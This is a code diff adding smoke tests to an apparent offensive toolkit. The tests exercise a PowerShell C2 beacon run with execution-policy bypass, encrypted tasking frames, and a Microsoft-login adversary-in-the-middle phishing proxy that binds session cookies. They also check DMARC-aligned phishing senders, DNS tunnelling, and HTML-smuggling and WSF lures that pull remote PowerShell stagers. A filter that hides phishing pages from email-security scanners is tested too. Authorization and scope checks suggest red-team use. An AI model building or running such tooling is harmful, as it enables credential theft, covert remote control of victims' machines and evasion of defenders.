@@ -194,6 +194,34 @@ def main() -> int:
               f"({show_sessions(store).splitlines()[0] if tasks else 'no tasks'})")
         # replay protection: re-sending old sequence must not re-execute
         check("task dispatched once", len([t for t in tasks if t["id"] == tid]) == 1)
+        # native PowerShell implant e2e (Windows hosts): register -> task -> output
+        import shutil as _shutil
+        import subprocess as _subprocess
+        if _shutil.which("powershell"):
+            from segf.c2.psbeacon import write_ps_beacon
+            _ps_path = write_ps_beacon(tmp / "psbeacon.ps1", "http://127.0.0.1:19443", psk,
+                                       interval=5, jitter=0.1,
+                                       state_path=str(tmp / "ps_state.json"))
+
+            def _run_ps():
+                return _subprocess.run(
+                    ["powershell", "-NoProfile", "-ExecutionPolicy", "Bypass",
+                     "-File", str(_ps_path), "-Once"],
+                    capture_output=True, text=True, timeout=120)
+
+            _r1 = _run_ps()
+            _m = re.search(r"SID=(\d+)", _r1.stdout or "")
+            _ps_ok = bool(_m)
+            if _ps_ok:
+                _ps_sid = int(_m.group(1))
+                _tid_ps = add_task(store, _ps_sid, "sysinfo")
+                _run_ps()
+                _run_ps()
+                _ps_ok = any(t["id"] == _tid_ps and t["status"] == "done"
+                             and "host" in (t["output"] or "") for t in store.tasks(_ps_sid))
+            check("powershell beacon e2e (register/task/output)", _ps_ok, f"(rc={_r1.returncode})")
+        else:
+            check("powershell beacon e2e (register/task/output)", True, "(powershell not found, skipped)")
     finally:
         c2.server.stop()
 
@@ -321,6 +349,111 @@ def main() -> int:
     quoted = re.findall(r'"([^"]*)"', dkim_line)
     check("dkim txt chunks <=255", all(len(q) <= 255 for q in quoted) and len(quoted) >= 2,
           f"({[len(q) for q in quoted]})")
+
+    # ---- real-world upgrades (1.1) -------------------------------------
+    # 11. Protocol v2 (AES-CBC+HMAC, PowerShell-implant frames) roundtrips
+    from segf.c2.protocol import seal_v2, open_sealed_versioned, register_frame_v2
+    v2key = b"v" * 32
+    v2text = seal_v2(v2key, 5, 9, {"tasks": [{"id": 2, "cmd": "whoami"}]})
+    _obj, _ver = open_sealed_versioned(v2key, 5, 9, v2text)
+    check("c2 v2 frame roundtrip + version detect",
+          _ver == 2 and _obj["tasks"][0]["cmd"] == "whoami"
+          and open_sealed(v2key, 5, 9, v2text)["tasks"][0]["cmd"] == "whoami")
+    reg2 = register_frame_v2(psk_from("test-psk-" + "0" * 40), host="ps-host", user="u", key=v2key)
+    check("c2 v2 register frame opens", open_register(psk_from("test-psk-" + "0" * 40), reg2)["host"] == "ps-host")
+
+    # 12. Trust-proxy: X-Forwarded-For determines client IP behind Caddy
+    from segf.net.web import HttpServer as _HS, Router as _Router, Response as _Resp
+    import http.client as _hc
+    _r = _Router()
+    _r.add("GET", "/ip", lambda req, p: _Resp.text(req.remote_ip))
+    _srv = _HS(_r, "127.0.0.1", 0, trust_proxy=True)
+    _srv.start()
+    _conn = _hc.HTTPConnection("127.0.0.1", _srv.port, timeout=10)
+    _conn.request("GET", "/ip", headers={"X-Forwarded-For": "203.0.113.7, 10.0.0.1"})
+    _body = _conn.getresponse().read().decode()
+    _conn.close(); _srv.stop()
+    check("trust-proxy client ip from XFF", _body.strip() == "203.0.113.7", f"({_body.strip()})")
+
+    # 13. AiTM: multi-host routing, mapped redirect rewrite, token-bound jars
+    from segf.aitm.proxy import Proxy, ProxyConfig, parse_host_map, ensure_cert
+    _pc = ProxyConfig(upstream="https://login.microsoftonline.com",
+                      public_base="https://login.example.com",
+                      host_map=parse_host_map(
+                          "login.example.com=https://login.microsoftonline.com,"
+                          "sts.example.com=https://account.activedirectory.windowsazure.com"),
+                      behind_proxy=True, trust_proxy=True)
+    _px = Proxy(_pc, store)
+    _ctx = _px._ctx_for({"host": "sts.example.com"})
+    check("aitm host-map routing",
+          _ctx.up_host == "account.activedirectory.windowsazure.com" and _ctx.pub_host == "sts.example.com")
+    check("aitm mapped redirect rewrite",
+          _px._rewrite_url("https://account.activedirectory.windowsazure.com/oauth2/authorize", _ctx)
+          == "https://sts.example.com/oauth2/authorize")
+    check("aitm jar key binds entry token",
+          _px._jar_key(("203.0.113.9", 1), {"cookie": "segf_aitm=tok123456789"}) == "tok123456789")
+    check("aitm jar key falls back to XFF",
+          _px._jar_key(("127.0.0.1", 1), {"x-forwarded-for": "198.51.100.4"}) == "198.51.100.4")
+    _cert, _key = ensure_cert(["*.example.com", "example.com"], tmp / "certs2")
+    from cryptography import x509 as _x509
+    _sans = _x509.load_pem_x509_certificate(Path(_cert).read_bytes()).extensions.get_extension_for_class(
+        _x509.SubjectAlternativeName).value.get_values_for_type(_x509.DNSName)
+    check("ensure_cert multi-SAN", set(_sans) == {"*.example.com", "example.com"}, f"({_sans})")
+
+    # 14. Mail: DMARC alignment of sender domain + live-send requirement
+    from segf.net.mailcheck import org_domain, dmarc_aligned, validate_sender_alignment
+    check("org domain co.uk", org_domain("mail.example.co.uk") == "example.co.uk")
+    check("dmarc aligned sibling subdomain", dmarc_aligned("it@mail.example.org", "login.example.org"))
+    try:
+        validate_sender_alignment("it@target.example", "sender.example.org")
+        check("unaligned dkim/from rejected", False)
+    except ScopeError:
+        check("unaligned dkim/from rejected", True)
+    try:
+        send_campaign(store, scope, "mfa-wave-1",
+                      smtp=SmtpConfig(host="127.0.0.1", port=2525, security="none"),
+                      authorization="SOW-2026-014", base_url="http://127.0.0.1:18099",
+                      dry_run=False, limit=1)
+        check("live send requires sender domain", False)
+    except ScopeError as _exc:
+        check("live send requires sender domain", "sender domain" in str(_exc))
+
+    # 15. DNS tunnel v2 fragmentation: large payload + idempotent replay
+    from segf.net.dns import DnsTunnelServer as _DTServer
+    import socket as _sock
+    _s = _sock.socket(); _s.bind(("127.0.0.1", 0)); _dport = _s.getsockname()[1]; _s.close()
+    _dsrv = _DTServer(bind="127.0.0.1", port=_dport, zone="t.example.com",
+                      handler=lambda o, p: {"echo_n": len(o.get("data", ""))})
+    threading.Thread(target=_dsrv.serve_forever, daemon=True).start()
+    time.sleep(0.4)
+    _dc = DnsTunnelClient(zone="t.example.com", server="127.0.0.1", port=_dport, session="smoke42")
+    _rep = _dc.send({"data": "y" * 900}, seq=3)
+    _rep2 = _dc.send({"data": "y" * 900}, seq=3)
+    _dsrv.stop()
+    check("dns tunnel fragmented roundtrip + replay cache",
+          bool(_rep) and _rep.get("echo_n") == 900 and bool(_rep2) and _rep2.get("echo_n") == 900)
+
+    # 16. Modern lures: HTML smuggle + WSF + bundle beacon.ps1
+    from segf.lures.gen import build_html_smuggle, build_wsf
+    _hs = build_html_smuggle(tmp / "smuggle.html", payload=b"PAYLOADBYTES", payload_name="Invoice.iso")
+    _hs_text = _hs.read_text(encoding="utf-8")
+    check("html smuggle carries payload",
+          "atob" in _hs_text and "Invoice.iso" in _hs_text and "UEFZTE9BREJZVEVT" in _hs_text)
+    _wsf = build_wsf("http://127.0.0.1/x.ps1", tmp / "doc.wsf")
+    check("wsf polyglot built", "<package>" in _wsf.read_text(encoding="utf-8"))
+    _bundle2 = build_bundle(tmp / "bundle2", stager_url="http://127.0.0.1:9/stager.ps1",
+                            host="files.example", beacon_psk=psk_from("bundle-psk"),
+                            c2_url="https://cdn.example.com", html_smuggle=True)
+    check("bundle includes ps beacon + smuggle",
+          Path(_bundle2.get("beacon", "")).exists()
+          and "AesManaged" in Path(_bundle2["beacon"]).read_text(encoding="utf-8")
+          and Path(_bundle2.get("html_smuggle", "")).exists())
+
+    # 17. Scanner UA filter
+    from segf.phish.landing import is_scanner_ua
+    check("scanner UA detected", is_scanner_ua("Proofpoint URL Defense") and is_scanner_ua("python-requests/2.x"))
+    check("browser UA not flagged", not is_scanner_ua(
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36"))
 
     print()
     if FAILURES:
